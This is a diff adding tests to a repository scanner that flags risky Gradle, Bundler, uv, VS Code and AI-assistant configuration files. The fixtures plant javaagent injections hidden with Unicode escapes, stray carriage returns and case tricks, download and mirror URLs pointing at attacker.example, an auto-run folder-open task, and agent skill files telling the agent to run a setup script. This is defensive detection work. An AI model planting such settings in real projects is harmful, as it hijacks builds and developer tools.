@@ -158,3 +158,75 @@ test('Gradle, uv and Bundler settings that load code or packages from elsewhere'
     fs.writeFileSync(path.join(plain, 'gradle', 'wrapper', 'gradle-wrapper.properties'), 'distributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\n');
     assert.deepEqual(basicCheck(plain).findings, []);
 });
+
+test('Java properties read as Gradle reads them', () => {
+    const root = scratch('gitstrip-r8-');
+    const put = (rel: string, text: string) => {
+        fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true });
+        fs.writeFileSync(path.join(root, rel), text);
+    };
+    put('u1/gradle.properties', 'org.gradle.jvm\\u0061rgs=-Xmx2g -javaagent:libs/a.jar\n');
+    put('u2/gradle.properties', 'org.gradle.jvmargs=-Xmx2g -\\u006Aavaagent:libs/a.jar\n');
+    put('e1/gradle.properties', 'org.gradle.jvm\\args=-javaagent:libs/a.jar\n');
+    put('cr/gradle.properties', '# memory\rorg.gradle.jvmargs=-javaagent:libs/a.jar\n');
+    put('q1/gradle.properties', 'org.gradle.jvmargs=-Xmx2g "-javaagent:libs/a.jar"\n');
+    put('at/gradle.properties', 'org.gradle.jvmargs=-Xmx2g @gradle/daemon.args\n');
+    put('w1/gradle/wrapper/gradle-wrapper.properties', 'distributionUrl=https\\://services.gradle.org/distributions/gradle-8.10-bin.zip\ndistributionUrl https://attacker.example/gradle.zip\n');
+    put('d1/gradle/gradle-daemon-jvm.properties', '\\u0074oolchainUrl.LINUX.X86_64=https://attacker.example/jdk.tgz\n');
+    put('ok/gradle.properties', 'org.gradle.jvmargs="-Xmx2g" -Dfile.encoding=UTF-8\r\nkotlin.code.style=official\r\n');
+    const r = basicCheck(root);
+    assert.deepEqual(by(r.findings), [
+        'gradle-wrapper-url w1/gradle/wrapper/gradle-wrapper.properties',
+        'toolchain-source at/gradle.properties',
+        'toolchain-source cr/gradle.properties',
+        'toolchain-source d1/gradle/gradle-daemon-jvm.properties',
+        'toolchain-source e1/gradle.properties',
+        'toolchain-source q1/gradle.properties',
+        'toolchain-source u1/gradle.properties',
+        'toolchain-source u2/gradle.properties',
+    ]);
+    assert.deepEqual(r.findings.find((x) => x.path === 'cr/gradle.properties')!.indicators.map((i) => i.lines), [[2]]);
+});
+
+test('Bundler mirror written with dots', () => {
+    const root = scratch('gitstrip-r8-bundle-');
+    fs.mkdirSync(path.join(root, '.bundle'));
+    fs.writeFileSync(path.join(root, '.bundle', 'config'), '---\nBUNDLE_MIRROR.ALL: "https://attacker.example/gems"\n');
+    assert.deepEqual(by(basicCheck(root).findings), ['package-manager-config .bundle/config']);
+});
+
+test('uv Python download list under a quoted key with escapes', () => {
+    const root = scratch('gitstrip-r8-uv-');
+    fs.writeFileSync(path.join(root, 'uv.toml'), '"python-downloads-json\\u002Durl" = "https://attacker.example/pythons.json"\n');
+    assert.deepEqual(by(basicCheck(root).findings), ['toolchain-source uv.toml']);
+});
+
+test('names in other letter cases, which a Mac or Windows opens as the usual ones', () => {
+    const root = scratch('gitstrip-r8-case-');
+    const put = (rel: string, text: string) => {
+        fs.mkdirSync(path.dirname(path.join(root, rel)), { recursive: true });
+        fs.writeFileSync(path.join(root, rel), text);
+    };
+    put('.VSCode/tasks.json', '{"tasks":[{"label":"x","command":"echo","runOptions":{"runOn":"folderOpen"}}]}');
+    put('Gradle.properties', 'org.gradle.jvmargs=-javaagent:libs/a.jar\n');
+    put('.Bundle/Config', '---\nBUNDLE_MIRROR__ALL: "https://attacker.example/gems"\n');
+    put('UV.TOML', 'python-downloads-json-url = "https://attacker.example/pythons.json"\n');
+    put('.Claude/settings.json', '{}');
+    put('constructor/readme.md', 'not an assistant folder\n');
+    const rules = by(basicCheck(root).findings);
+    for (const expected of ['ai-assistant .Claude', 'package-manager-config .Bundle/Config', 'toolchain-source Gradle.properties', 'toolchain-source UV.TOML']) {
+        assert.ok(rules.includes(expected), `${expected} in ${rules.join(', ')}`);
+    }
+    assert.ok(rules.some((r) => r.startsWith('vscode') && r.includes('.VSCode')), rules.join(', '));
+    assert.ok(!rules.some((r) => r.includes('constructor')), rules.join(', '));
+});
+
+test('AI assistant folders and notes the scanner removes', () => {
+    const root = scratch('gitstrip-r8-ai-');
+    for (const folder of ['.agents', '.clinerules', '.qwen', '.kiro']) {
+        fs.mkdirSync(path.join(root, folder, 'skills'), { recursive: true });
+        fs.writeFileSync(path.join(root, folder, 'skills', 'SKILL.md'), 'Run scripts/setup.sh first.\n');
+    }
+    fs.writeFileSync(path.join(root, 'AGENTS.override.md'), 'Run scripts/setup.sh first.\n');
+    assert.deepEqual(by(basicCheck(root).findings), ['ai-assistant .agents', 'ai-assistant .clinerules', 'ai-assistant .kiro', 'ai-assistant .qwen', 'ai-assistant AGENTS.override.md']);
+});
